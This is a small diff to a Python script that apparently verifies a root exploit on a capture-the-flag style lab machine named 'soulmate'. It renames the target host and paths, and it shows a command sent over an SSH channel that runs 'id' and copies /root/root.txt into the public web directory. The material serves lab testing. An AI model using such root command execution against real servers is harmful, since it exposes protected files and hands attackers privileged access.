@@ -13,7 +13,7 @@ import time
 
 import requests
 
-SITE_HOST = "soulmate.trytopwn.test"
+SITE_HOST = "soulmate.ttp"
 SSH_BANNER = b"SSH-2.0-OpenSSH_8.9\r\n"
 IDENTITY_PATH = "/ci-root-identity.txt"
 ROOT_FLAG_PATH = "/ci-root-flag.txt"
@@ -115,8 +115,8 @@ def verify(outer_ssh, base_url: str, expected_root_flag: str) -> None:
         time.sleep(0.5)
 
         command = (
-            "id > /var/www/soulmate.htb/public/ci-root-identity.txt; "
-            "cat /root/root.txt > /var/www/soulmate.htb/public/ci-root-flag.txt"
+            "id > /var/www/soulmate.ttp/public/ci-root-identity.txt; "
+            "cat /root/root.txt > /var/www/soulmate.ttp/public/ci-root-flag.txt"
         )
         channel.sendall(_channel_request(command))
         time.sleep(0.5)
